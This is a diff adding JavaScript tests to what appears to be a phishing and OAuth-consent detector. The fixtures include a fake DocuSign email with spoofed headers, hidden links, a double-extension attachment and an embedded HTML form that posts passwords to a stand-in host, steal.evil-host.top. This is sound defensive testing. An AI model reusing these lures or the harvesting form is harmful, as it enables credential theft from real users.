@@ -423,3 +423,51 @@ test('security fixes: blank-only text lines and damaged PDFs give clean results'
   const bad = [Buffer.from('%PDF-1.4' + 'x'.repeat(1000)), Buffer.alloc(500), Buffer.from('not a pdf')];
   for (const b of bad) await assert.rejects(() => C.pageCount(b), /not a PDF Silos can read/);
 });
+
+test('OAuth consent phishing: Microsoft, Google, GitHub, DocuSign and fake DocuSign / password-expiry pages', () => {
+  const C = require('../src/consent'), P = require('../src/phish');
+  const ms = C.analyze('https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=11111111-2222-3333-4444-555555555555&scope=Mail.ReadWrite+offline_access&redirect_uri=https%3A%2F%2Fapp.example%2Fcb');
+  assert.equal(ms.risk, 'high'); assert.ok(ms.high.includes('Mail.ReadWrite'));
+  assert.equal(C.analyze('https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=1fec8e78-bce4-4aaf-ab1b-5451cc387264&scope=openid+offline_access&redirect_uri=https%3A%2F%2Fteams.microsoft.com%2F').risk, 'info');
+  assert.equal(C.analyze('https://login.microsoftonline.com/contoso.com/adminconsent?client_id=abc').risk, 'high');
+  const g = C.analyze('https://accounts.google.com/o/oauth2/v2/auth?client_id=1&scope=https%3A%2F%2Fmail.google.com%2F&access_type=offline&redirect_uri=https%3A%2F%2Fabc.trycloudflare.com%2Fcb');
+  assert.equal(g.risk, 'high'); assert.ok(g.reasons.some(r => /tunnel/.test(r.text)));
+  assert.equal(C.analyze('https://accounts.google.com/o/oauth2/v2/auth?client_id=1&scope=openid+email+profile&redirect_uri=https%3A%2F%2Fapp.example.com').risk, 'info');
+  assert.equal(C.analyze('https://github.com/login/oauth/authorize?client_id=x&scope=repo').risk, 'warn');
+  assert.equal(C.analyze('https://account-d.docusign.com/oauth/auth?scope=signature%20impersonation&client_id=a&redirect_uri=https%3A%2F%2Fapp.top%2Fcb').risk, 'high');
+  assert.equal(C.analyze('https://example.com/'), null); assert.equal(C.analyze('not a url'), null);
+  assert.ok(C.analyze('https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=q&scope=Mail.Read&redirect_uri=https%3A%2F%2Fa.example%2Fcb', { fromHost: 'outlook.office.com' }).reasons.some(r => /mailbox/.test(r.text)));
+  const pg = o => P.assessPage(Object.assign({ url: 'https://secure-docs.example.top/view', title: 'Mail', text: '', hasPassword: true, inputs: ['email', 'password'], resHosts: [], formActions: [] }, o));
+  assert.ok(pg({ text: 'Your password will expire in 24 hours. Keep same password. Log in now.' }).reasons.some(r => r.code === 'expirylure'));
+  assert.ok(pg({ title: 'DocuSign - Review Document', resHosts: ['docucdn-a.akamaihd.net'], text: 'A completed document is waiting. Review and sign now.' }).reasons.some(r => r.code === 'docusignlure'));
+  assert.equal(P.assessPage({ url: 'https://app.docusign.net/signing/x', title: 'DocuSign', text: 'Review and sign document.', hasPassword: false, inputs: [], resHosts: [], formActions: [] }).verdict, 'ok');
+});
+
+test('email check: fake DocuSign message, hidden links, wrapped links, attachments, SPF server match', async () => {
+  const M = require('../src/mailcheck');
+  const q = s => Buffer.from(s).toString('base64');
+  const evil = [
+    'Received: from mail.evil-host.top (mail.evil-host.top [203.0.113.45]) by mx.example.com with ESMTP',
+    'Received: from [10.0.0.5] (unknown [10.0.0.5]) by mail.evil-host.top',
+    'Authentication-Results: mx.example.com; spf=fail smtp.mailfrom=evil-host.top; dkim=none; dmarc=fail header.from=docusign-secure.top',
+    'Return-Path: <bounce@evil-host.top>', 'From: "DocuSign System" <dse@docusign-secure.top>', 'Reply-To: <help@gmail-support.xyz>', 'Subject: Completed: Please review and sign',
+    'MIME-Version: 1.0', 'Content-Type: multipart/mixed; boundary="B"', '', '--B', 'Content-Type: text/html; charset=utf-8', '',
+    '<div style="display:none;font-size:0">hidden http://hidden.example.top/x</div><p>Your password will expire in 24 hours. Keep same password.</p>',
+    '<a href="https://urldefense.com/v3/__https://login-docs.evil-host.top/r?u=1__;!!abc" style="background:#ffc820;padding:12px 30px;border-radius:4px">REVIEW DOCUMENT</a>',
+    '<a href="https://www.docusign.net/">www.docusign.net</a><a href="https://tracker.evil-host.top/c" style="font-size:0">x</a>',
+    '--B', 'Content-Type: text/html; name="Review.html"', 'Content-Disposition: attachment; filename="Review.html"', 'Content-Transfer-Encoding: base64', '', q('<form action="https://steal.evil-host.top/p"><input type="password"></form>'),
+    '--B', 'Content-Type: application/octet-stream', 'Content-Disposition: attachment; filename="Invoice.pdf.exe"', 'Content-Transfer-Encoding: base64', '', q('MZ...'), '--B--', ''].join('\r\n');
+  const spf = async (ip, d) => M.spfAllows(ip, d, async n => ({ 'docusign.net': ['v=spf1 ip4:198.51.100.0/24 include:_s.example.com -all'], '_s.example.com': ['v=spf1 ip6:2001:db8::/32 ip4:192.0.2.0/24 ~all'] }[n] || []));
+  assert.equal((await spf('198.51.100.7', 'docusign.net')).ok, true); assert.equal((await spf('192.0.2.9', 'docusign.net')).ok, true); assert.equal((await spf('2001:db8::5', 'docusign.net')).ok, true); assert.equal((await spf('203.0.113.45', 'docusign.net')).ok, false);
+  const s = await spf('203.0.113.45', 'docusign.net'); const r = await M.analyze(M.parseEml(evil), { spf: [{ ip: '203.0.113.45', domainChecked: 'docusign', ok: s.ok, listed: s.listed }] });
+  const codes = r.reasons.map(x => x.code); assert.equal(r.verdict, 'danger');
+  for (const c of ['dsfrom', 'dsname', 'replyto', 'authfail', 'ipnotds', 'expirylure', 'badlinks', 'dsattach']) assert.ok(codes.includes(c), c);
+  assert.ok(r.links.some(l => l.kind === 'button' && l.host === 'login-docs.evil-host.top' && l.verdict === 'danger' && l.original));
+  assert.ok(r.links.some(l => l.kind === 'hidden' && l.verdict === 'danger')); assert.ok(r.attachments.some(a => /two endings/.test(a.notes.map(n => n.text).join(' '))));
+  const good = ['Received: from smtp.docusign.net ([198.51.100.7]) by mx.example.com', 'Authentication-Results: mx; spf=pass; dkim=pass header.d=docusign.net; dmarc=pass', 'From: "Jane via DocuSign" <dse_na4@docusign.net>', 'Subject: Please sign: Contract', 'Content-Type: text/html; charset=utf-8', '',
+    '<a href="https://na4.docusign.net/Signing/EmailStart.aspx?a=1" style="background:#ffc820;padding:12px 30px">REVIEW DOCUMENT</a>'].join('\r\n');
+  const g = await M.analyze(M.parseEml(good), { spf: [{ ip: '198.51.100.7', domainChecked: 'docusign', ok: true, listed: true }] });
+  assert.equal(g.verdict, 'ok'); assert.ok(g.links[0].docusign && g.links[0].button);
+  assert.equal(M.unwrap('https://nam.safelinks.protection.outlook.com/?url=https%3A%2F%2Fexample.org%2Fa&data=x').url, 'https://example.org/a');
+  assert.throws(() => M.parseEml(Buffer.alloc(31e6)), /too large/);
+});
